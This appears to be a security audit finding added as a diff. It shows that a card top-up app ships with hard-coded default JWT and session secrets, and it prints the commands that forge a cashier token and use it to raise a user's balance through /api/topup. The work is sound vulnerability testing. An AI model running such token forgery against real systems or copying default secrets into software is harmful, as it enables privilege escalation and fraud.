@@ -1,0 +1,27 @@
+# Finding 03 - hard-coded JWT/session signing keys : BASELINE (625f72f), :8091
+# 2026-12-13T00:37:02Z
+
+Both signing keys are public defaults:
+    JWT_SECRET  = 'supersecret'      (web/app.py default, not overridden)
+    SECRET_KEY  = 'dev-session-key'  (docker-compose.yml)
+
+## Attack: forge a *cashier* API token with the public JWT secret - NO login, NO password
+$ python3 forge_jwt.py supersecret '{"user_id":2,"username":"cashier.wu","role":"cashier"}'
+forged token: [redacted]
+
+bob balance before: bob balance=12.50
+
+## Use the forged token on the cashier-only endpoint /api/topup
+$ curl -H 'Authorization: Bearer <forged>' -H 'Content-Type: application/json' \
+       -d '{"username":"bob","amount":5}' /api/topup
+{
+  "added": "5.00",
+  "card": "bob",
+  "ok": true
+}
+
+[HTTP 200]
+
+bob balance after:  bob balance=17.50
+
+=> A forged token signed with the public secret is accepted as a real cashier.
